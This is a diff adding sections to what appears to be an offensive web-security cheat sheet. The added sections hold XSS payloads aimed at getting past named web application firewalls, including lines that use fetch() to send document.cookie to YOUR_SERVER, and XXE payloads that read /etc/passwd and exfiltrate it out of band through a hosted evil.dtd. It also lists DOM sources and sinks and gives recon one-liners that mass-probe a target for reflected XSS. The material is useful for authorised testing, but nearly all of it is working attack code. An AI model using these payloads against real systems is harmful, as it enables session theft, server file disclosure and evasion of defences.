@@ -420,3 +420,126 @@ curl -X POST "https://auth.target.com/token" \
 # invalid_grant = public client (no secret needed)
 # invalid_client = confidential client
 ```
+
+## XSS WAF-Specific Bypass Payloads
+
+```html
+<!-- CloudFlare -->
+<svg onload=alert&#0000000040document.cookie)>
+<svg/oNLY%3d1/**/On+ONLoaD%3dco\u006efirm%26%23x28%3b%26%23x29%3b>
+<Svg Only=1 OnLoad=confirm(atob("Q2xvdWRmbGFyZSBCeXBhc3NLZCA6KQ=="))>
+
+<!-- CloudFront -->
+<details/open/ontoggle=confirm('XSS')>
+">%0D%0A%0D%0A<x '="foo"><x foo='><img src=x onerror=javascript:alert(1)//>
+
+<!-- ModSecurity -->
+<svg onload='new Function*["Y000!"].find(al\u0065rt)*'>
+
+<!-- Imperva -->
+<details x=xxxxxxxx 2 Open ontoggle=k&#x0000000000061;alert&#x000000028;origin&#x000029;>
+
+<!-- Shadow DOM isolation (evades DOM scanners) -->
+<div id="x"><script>
+document.getElementById('x').attachShadow({mode:'closed'}).innerHTML=
+'<img src=x onerror=fetch("https://YOUR_SERVER/?c="+document.cookie)>';
+</script></div>
+
+<!-- dialog vector (less filtered than script/img) -->
+<dialog open onclose="fetch('https://YOUR_SERVER/?c='+document.cookie)">
+
+<!-- Comment injection bypass -->
+e/**/v/**/a/**/l(document./**/cookie)
+```
+
+## DOM XSS Sources and Sinks
+
+```
+Sources (where input enters):
+  document.url, document.documentURI, document.baseURI, document.referrer
+  location, location.href, location.search, location.hash, location.pathname
+  window.name, window.referrer
+
+Sinks (where input executes):
+  element.innerHTML, element.outerHTML
+  eval(), setTimeout(), setInterval()
+  document.write(), document.writeln()
+  jQuery: $(), .html(), .append()
+  Angular: bypassSecurityTrustHtml()
+  React: dangerouslySetInnerHTML
+```
+
+## XXE Advanced Payloads
+
+```xml
+<!-- Basic file read -->
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<test>&xxe;</test>
+
+<!-- Blind XXE via OOB (parameter entity) -->
+<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://YOUR_SERVER/evil.dtd"> %xxe;]>
+<test></test>
+
+<!-- evil.dtd hosted on YOUR_SERVER: -->
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfiltrate SYSTEM 'http://YOUR_SERVER/?p=%file;'>">
+%eval;
+%exfiltrate;
+
+<!-- Error-based exfiltration (no OOB needed) -->
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///null/%file;'>">
+%eval;
+%error;
+
+<!-- XInclude (when you can't control DOCTYPE) -->
+<foo xmlns:xi="http://www.w3.org/2001/XInclude">
+<xi:include parse="text" href="file:///etc/passwd"/></foo>
+
+<!-- File upload XXE via SVG -->
+<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]>
+<svg xmlns="http://www.w3.org/2000/svg">
+<text font-size="16" x="0" y="16">&xxe;</text></svg>
+
+<!-- XXE via DOCX/XLSX (modify [Content_Types].xml inside the zip) -->
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+
+<!-- Local DTD repurposing (when OOB is blocked) -->
+<!DOCTYPE foo [
+<!ENTITY % local_dtd SYSTEM "file:///usr/share/yelp/dtd/docbookx.dtd">
+<!ENTITY % ISOamso '
+<!ENTITY &#x25; file SYSTEM "file:///etc/passwd">
+<!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///null/&#x25;file;&#x27;>">
+&#x25;eval;
+&#x25;error;
+'>
+%local_dtd;
+]>
+```
+
+## XSS Recon One-Liners
+
+```bash
+# URLs with parameters (XSS candidates):
+echo "target.com" | gau | grep "=" | uro | tee param_urls.txt
+
+# XSS-specific filtered URLs:
+echo "target.com" | gau | gf xss | uro | tee xss_candidates.txt
+
+# Full pipeline with reflection checking:
+echo "target.com" | gau | gf xss | uro | Gxss | kxss | tee xss_output.txt
+
+# Instant reflection test:
+echo "target.com" | gau | grep '=' | qsreplace '"><script>alert(1)</script>' | \
+  while read host; do curl -s --path-as-is --insecure "$host" | \
+  grep -qs "<script>alert(1)</script>" && echo "VULN: $host"; done
+
+# JS variable extraction (hidden XSS vectors):
+echo "target.com" | gau | egrep -i "\.js$" | egrep -v "\.json" | \
+  while read url; do curl -s "$url" | grep -Eo "var [a-zA-Z0-9_]+" | \
+  sed "s/var /${url}?/g"; done
+
+# Subdomains + params combo:
+subfinder -d target.com -silent | gau | grep "=" | uro | tee full_surface.txt
+```
